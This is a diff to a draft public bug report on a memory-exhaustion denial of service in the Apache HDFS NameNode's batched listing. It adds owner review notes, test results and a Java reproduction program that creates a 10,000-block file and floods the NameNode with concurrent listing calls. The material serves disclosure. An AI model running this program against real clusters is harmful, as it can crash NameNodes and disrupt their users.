@@ -2,6 +2,14 @@
 
 ## Notes for the owner (not part of the report)
 
+- **Owner review 2026-12-12 (O2):** body now states plainly that legal files did not OOM at the 30 GiB default heap
+  (the default-heap OOM needs the `concat` file); added a ~35-line legal-file reproduction with the standard API
+  (from the B30 harness `WriteWide.java` + `StockBatch.java`, W-arm shape: one 10,000 × 1 MiB file named 100 times,
+  10 concurrent calls; compiles against the 3.4.2 jars, not re-run in this form). Settled as suggested: Hadoop B9
+  (`concat`) not reported now (second wave); B30 boundary "up to 16 GiB"; novelty wording kept; `concat` only in prose;
+  side findings left out. Account line waits on the JIRA real-name decision (`FIRST-WAVE.md`). On the day of sending:
+  re-check trunk; convert to JIRA markup.
+
 - **Channel and address / JIRA project:** public Apache JIRA, project **HDFS**, `Bug`, from the account without the real
   name. Not a `security@` case: under Kerberos the trigger needs an authenticated principal (by code; see P).
 - **One report for S1 and B30 (root-cause group `H-batched-listing`): yes.** Both are the same defect (the per-listing
@@ -91,6 +99,8 @@ paths:
 - One file of 49,152 one-byte blocks, built with `concat` (which does not check `max-blocks-per-file`, see HDFS-15392),
   named 100 times: each call builds 4,915,200 `LocatedBlock`s (1.47 GB serialized). OOM at the **JVM-default heap
   (30.0 GiB)** 3/3, after 453–557 s.
+- With legal files only, the 30 GiB default heap did **not** run out of memory (≈ 69 % of the worst minute in GC, and
+  the probe client kept being served); the default-heap OOM above needs the `concat`-built file.
 - Controls, 0/3 each: one path per call; 2 concurrent calls; legal files at the default heap.
 
 Both response sizes are above the client's default `ipc.maximum.response.length`. After the OOM the NameNode stays up
@@ -114,4 +124,40 @@ tokens).
 - HDFS-15392: `concat` creates many small blocks; this issue needs none (legal files suffice).
 - HADOOP-8942: a different holder (the responder queue).
 
-A reproduction program is available on request.
+*Reproduction program* (legal-file variant, standard client API only; NameNode with `HADOOP_HEAPSIZE_MAX=8g`, run as an
+ordinary user in its home directory):
+
+```java
+import java.net.URI;
+import java.util.ArrayList;
+import java.util.List;
+import org.apache.hadoop.conf.Configuration;
+import org.apache.hadoop.fs.*;
+import org.apache.hadoop.hdfs.DistributedFileSystem;
+
+public class BatchedListingLocations {
+  public static void main(String[] args) throws Exception {
+    DistributedFileSystem fs = (DistributedFileSystem) FileSystem.get(new URI(args[0]), new Configuration());
+    Path file = new Path(args[1]);                     // e.g. /user/<you>/wide
+    if (!fs.exists(file)) {                            // 10,000 blocks of 1 MiB (= max-blocks-per-file, min block size)
+      byte[] mib = new byte[1 << 20];
+      try (FSDataOutputStream o = fs.create(file, true, 65536, (short) 1, 1L << 20)) {
+        for (int i = 0; i < 10_000; i++) o.write(mib);
+      }
+    }
+    List<Path> paths = new ArrayList<>();
+    for (int i = 0; i < 100; i++) paths.add(file);     // dfs.batched.ls.limit = 100 paths
+    List<Thread> ts = new ArrayList<>();
+    for (int t = 0; t < 10; t++) {                     // one call per IPC handler (10 by default)
+      Thread th = new Thread(() -> {
+        try {
+          RemoteIterator<PartialListing<LocatedFileStatus>> it = fs.batchedListLocatedStatusIterator(paths);
+          while (it.hasNext()) it.next();              // each call locates 100 x 10,000 blocks
+        } catch (Exception e) { System.out.println(e); }
+      });
+      th.start(); ts.add(th);
+    }
+    for (Thread th : ts) th.join();
+  }
+}
+```
